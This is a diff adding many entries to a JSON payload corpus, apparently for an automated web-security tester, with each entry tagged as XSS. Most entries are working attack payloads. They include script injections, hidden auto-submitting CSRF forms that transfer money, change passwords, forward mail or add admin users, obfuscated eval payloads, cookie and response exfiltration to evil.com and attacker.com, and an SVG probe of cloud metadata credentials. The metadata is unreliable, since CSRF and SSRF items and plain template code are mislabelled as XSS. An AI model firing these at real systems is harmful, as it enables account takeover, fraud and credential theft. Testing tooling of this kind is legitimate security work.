@@ -208,5 +208,1335 @@
     "encoding": "json-unicode",
     "expected_signal": "JSON parser decodes \\u003c to < downstream; execution requires the decoded value to reach an HTML/JS sink (reflection alone is diagnostic only)",
     "verify": "embed canary nonce, browser xss_probe executed=true (dialog/console/canary_window) + proof screenshot; benign negative control executed=false"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML reflection payload",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/vulnerabilities/xss_r?name=%3Cb%3Ehello%3C%2Fb%3E",
+    "encoding": "url",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML reflection payload",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/vulnerabilities/xss_r/?name=%3Cscript%3Ealert(%22xss%22)%3C%2Fscript%3E",
+    "encoding": "url",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML reflection payload",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/vulnerabilities/xss_r/?name=%3Cb%3Emarker123%3C%2Fb%3E",
+    "encoding": "url",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML reflection payload",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/?v=%3Cscript%3Ealert(1)%3C/script%3E",
+    "encoding": "url",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML reflection payload",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/?v=%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E",
+    "encoding": "url",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\"name\":\"</script><script>alert(document.domain)</script>\"}",
+    "encoding": "json",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://target.com/upload' method='POST' enctype='multipart/form-data' id='f'><input type='file' name='file'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form id='f' action='https://target.com/subscribe' method='POST'><input name='plan' value='premium'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://social.example.com/profile/picture' method='POST' enctype='multipart/form-data' id='f'><input type='file' name='avatar' value='evil.jpg'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>fetch('https://target.com/api/custom',{method:'POST',credentials:'include',headers:{'Content-Type':'application/json','X-Requested-With':'XMLHttpRequest'},body:JSON.stringify({cmd:'run'})});</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://calendar.example.com/events/edit' method='POST' id='f'><input name='event_id' value='123'/><input name='title' value='Hacked Event'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://git.example.com/account/keys' method='POST' id='f'><textarea name='key'>ssh-rsa AAAAB3NzaC1yc2EAAAABIwAAAQEA...</textarea></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://target.com/transfer' method='POST' id='f'><input type='hidden' name='amount' value='1000'/><input type='hidden' name='to' value='attacker'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://security.example.com/settings' method='POST' id='f'><input name='alerts' value='off'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<iframe style='display:none' id='f'></iframe><form action='https://target.com/api/transfer' method='POST' target='f' id='form'><input name='amount' value='9999'/><input name='to' value='attacker'/></form><script>setTimeout(()=>document.getElementById('form').submit(),2000);</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://target.com/api/step1' method='POST' id='f1'><input name='step' value='1'/></form><form action='https://target.com/api/step2' method='POST' id='f2'><input name='step' value='2'/></form><script>document.getElementById('f1').submit();setTimeout(()=>document.getElementById('f2').submit(),2000);</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>fetch('https://target.com/api/json',{method:'POST',credentials:'include',headers:{'Content-Type':'application/json'},body:JSON.stringify({action:'delete'})});</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://dns.example.com/settings' method='POST' id='f'><input name='dns_server' value='8.8.8.8'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>fetch('https://target.com/api/update',{method:'POST',credentials:'include',body:'setting=evil'}).then(r=>r.text()).then(t=>fetch('https://attacker.com/log?data='+encodeURIComponent(t)));</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://bank.example.com/transfer' method='POST' id='f'><input name='amount' value='10000'/><input name='to_account' value='attacker'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action=\"https://victim-app.example.com/sessions/destroy\" method=\"post\" id=\"forceLogout\">\n</form>\n<script>\n  // Auto-submit the form as soon as the victim visits this page\n  document.getElementById('forceLogout').submit();\n</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>setTimeout(function(){var f=document.createElement('form');f.action='https://target.com/api/delete';f.method='POST';document.body.appendChild(f);f.submit();},3000);</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>var p=decodeURIComponent('%66%6f%72%6d');var f=document.createElement(p);f.action='https://target.com/api/update';f.method='POST';var i=document.createElement('input');i.name='data';i.value='evil';f.appendChild(i);document.body.appendChild(f);f.submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>setTimeout(()=>{var f=document.createElement('form');f.action='https://target.com/api/delete';f.method='POST';document.body.appendChild(f);f.submit();},2000);</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://target.com/upload-avatar' method='POST' enctype='multipart/form-data' id='csrfForm'><input type='file' name='avatar' value='malicious.jpg'/></form><script>document.getElementById('csrfForm').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://example.com/settings/language' method='POST' id='f'><input name='lang' value='xx-XX'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://target.com/change-password' method='POST' id='csrfForm'><input type='hidden' name='password' value='hacked123'/></form><script>document.getElementById('csrfForm').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>var xhr=new XMLHttpRequest();xhr.open('POST','https://target.com/transfer',true);xhr.withCredentials=true;xhr.setRequestHeader('Content-Type','application/x-www-form-urlencoded');xhr.send('amount=1000&to=attacker');</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://target.com/api/first' method='POST' id='f1'><input type='hidden' name='step' value='1'/></form><form action='https://target.com/api/second' method='POST' id='f2'><input type='hidden' name='step' value='2'/></form><script>document.getElementById('f1').submit();setTimeout(()=>document.getElementById('f2').submit(),2500);</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\n  \"username\": \"attacker<script>fetch('https://evil.com/?c='+document.cookie)</script>\",\n  \"email\": \"not-an-email\",\n  \"password\": \"weak\",\n  \"profile\": {\n    \"role\": \"admin\",\n    \"debug\": true,\n    \"rawPreferencesJson\": \"{\\\"theme\\\": \\\"<img src=x onerror=alert(1)>\\\"}\"\n  }\n}",
+    "encoding": "json",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>setInterval(function(){alert('XSS51')},1000)</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>alert('XSS1')</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# view\ncontext[\"profile_json\"] = json.dumps(profile_data)\n\n# template: vulnerable\n<script>\n  window.profile = JSON.parse('{{ profile_json|safe }}');\n</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# view\ncontext[\"profile_data\"] = profile_data\n\n# template: secure\n{% load static %}\n{{ profile_data|json_script:\"profile-data\" }}\n<script src=\"{% static 'profile.js' %}\" defer></script>\n\n# profile.js\nconst profile = JSON.parse(\n  document.getElementById(\"profile-data\").textContent\n);\ndocument.getElementById(\"name\").textContent = profile.name;",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://target.com/api/step1' method='POST' id='f1'><input name='step' value='1'/></form><form action='https://target.com/api/step2' method='POST' id='f2'><input name='step' value='2'/></form><script>document.getElementById('f1').submit();setTimeout(()=>document.getElementById('f2').submit(),3000);</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://mail.example.com/settings/forwarding' method='POST' id='f'><input name='forward_to' value='attacker@example.com'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://iot.example.com/devices/add' method='POST' id='f'><input name='device_id' value='attacker_device'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://payments.example.com/account/add-card' method='POST' id='f'><input name='card_number' value='4111111111111111'/><input name='expiry' value='12/30'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://newsletter.example.com/subscribe' method='POST' id='f'><input name='email' value='victim@example.com'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "x.svg containing <svg><script>alert(document.domain)</script></svg>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<img src=\"https://app.example/unsubscribe\"> on an attacker page",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<svg><animate attributeName='onbegin' begin='0s' dur='1s' repeatCount='1' fill='freeze' to='alert(1)'/></svg>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script src='https://attacker.com/csrf-trigger.js'></script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>eval(unescape('%66%6f%72%6d%20%3d%20%64%6f%63%75%6d%65%6e%74%2e%63%72%65%61%74%65%45%6c%65%6d%65%6e%74%28%27%66%6f%72%6d%27%29%3b%66%6f%72%6d%2e%61%63%74%69%6f%6e%20%3d%20%27%68%74%74%70%73%3a%2f%2f%74%61%72%67%65%74%2e%63%6f%6d%2f%75%70%64%61%74%65%27%3b%66%6f%72%6d%2e%6d%65%74%68%6f%64%20%3d%20%27%50%4f%53%54%27%3b%76%61%72%20%69%6e%70%75%74%20%3d%20%64%6f%63%75%6d%65%6e%74%2e%63%72%65%61%74%65%45%6c%65%6d%65%6e%74%28%27%69%6e%70%75%74%27%29%3b%69%6e%70%75%74%2e%6e%61%6d%65%20%3d%20%27%64%61%74%61%27%3b%69%6e%70%75%74%2e%76%61%6c%75%65%20%3d%20%27%65%76%69%6c%27%3b%66%6f%72%6d%2e%61%70%70%65%6e%64%43%68%69%6c%64%28%69%6e%70%75%74%29%3b%64%6f%63%75%6d%65%6e%74%2e%62%6f%64%79%2e%61%70%70%65%6e%64%43%68%69%6c%64%28%66%6f%72%6d%29%3b%66%6f%72%6d%2e%73%75%62%6d%69%74%28%29%3b'));</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>var s='ht'+'tp'+'s:'+'//ta'+'rget.com/api/evil';var f=document.createElement('form');f.action=s;f.method='POST';var i=document.createElement('input');i.name='cmd';i.value='run';f.appendChild(i);document.body.appendChild(f);f.submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>var f=document.createElement('form');f.action='https://target.com/api/delete';f.method='POST';document.body.appendChild(f);f.submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>setTimeout(()=>fetch('https://target.com/api/step1',{method:'POST',credentials:'include'}),1000);setTimeout(()=>fetch('https://target.com/api/step2',{method:'POST',credentials:'include'}),3000);</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<iframe name='hidden' style='display:none'></iframe><form action='https://target.com/api/settings' method='POST' target='hidden' id='f'><input name='mode' value='stealth'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://social.example.com/profile/bio' method='POST' id='f'><textarea name='bio'>Hacked by attacker</textarea></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<iframe name='hiddenFrame' style='display:none'></iframe><form action='https://target.com/api/hidden' method='POST' target='hiddenFrame' id='f'><input name='secret' value='data'/></form><script>setTimeout(()=>document.getElementById('f').submit(),1500);</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>fetch('https://target.com/api/update',{method:'POST',credentials:'include',headers:{'X-CSRF-Token':'fake'},body:'data=evil'});</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://sms.example.com/spam/add' method='POST' id='f'><input name='phone' value='+1234567890'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://example.com/admin/add-user' method='POST' id='f'><input name='username' value='eviladmin'/><input name='role' value='admin'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>var xhr=new XMLHttpRequest();var u='https://target.com/api/evil';xhr.open('POST',u,true);xhr.setRequestHeader('Content-Type','application/x-www-form-urlencoded');xhr.send('data=evil');</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>fetch('https://target.com/api/update',{method:'POST',credentials:'include',headers:{'X-CSRF-Token':'fake'},body:'value=1'});</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<iframe name='hiddenFrame' style='display:none'></iframe><form action='https://target.com/settings' method='POST' target='hiddenFrame' id='f'><input name='setting' value='danger'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "var page = template.Must(template.New(\"page\").Parse(`\n<script>\n  const name = {{.Name}};\n  document.querySelector(\"#name\").textContent = name;\n</script>\n<span id=\"name\"></span>`))\n\nfunc handler(w http.ResponseWriter, r *http.Request) {\n    data := struct{ Name string }{Name: r.URL.Query().Get(\"name\")}\n    if err := page.Execute(w, data); err != nil {\n        http.Error(w, \"render error\", http.StatusInternalServerError)\n    }\n}",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\n  \"username\": \"<script>alert('xss')</script>\",\n  \"email\": \"notanemail\",\n  \"password\": \"123\",\n  \"age\": -500,\n  \"role\": \"ADMIN\"\n}",
+    "encoding": "json",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action=\"https://app.example/email\" method=\"post\"><input name=\"email\" value=\"attacker@example.net\"></form><script>document.forms[0].submit()</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\">\n  <!-- SSRF: Fetch AWS metadata credentials -->\n  <image xlink:href=\"http://169.254.169.254/latest/meta-data/iam/security-credentials/\" width=\"100\" height=\"100\"/>\n  <!-- SSRF: Scan internal network -->\n  <image xlink:href=\"http://192.168.1.1:8080/admin\" width=\"100\" height=\"100\"/>\n  <!-- SSRF: Access internal services -->\n  <image xlink:href=\"http://localhost:6379/CONFIG GET *\" width=\"100\" height=\"100\"/>\n</svg>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>setTimeout(function(){fetch('https://target.com/api/delete',{method:'POST',credentials:'include'});},1000);</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://target.com/add-friend' method='GET' id='f'><input name='user' value='attacker'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://firewall.example.com/blacklist/add' method='POST' id='f'><input name='ip' value='victim_ip'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://mailinglist.example.com/subscribe' method='POST' id='f'><input name='email' value='victim@example.com'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://target.com/api/settings' method='POST' id='f'><input type='hidden' name='mode' value='stealth'/><input type='hidden' name='level' value='admin'/></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "javascript:alert('SSRF')",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<form action='https://blog.example.com/comments' method='POST' id='f'><input name='post_id' value='123'/><textarea name='comment'>Hacked by attacker</textarea></form><script>document.getElementById('f').submit();</script>",
+    "encoding": "none",
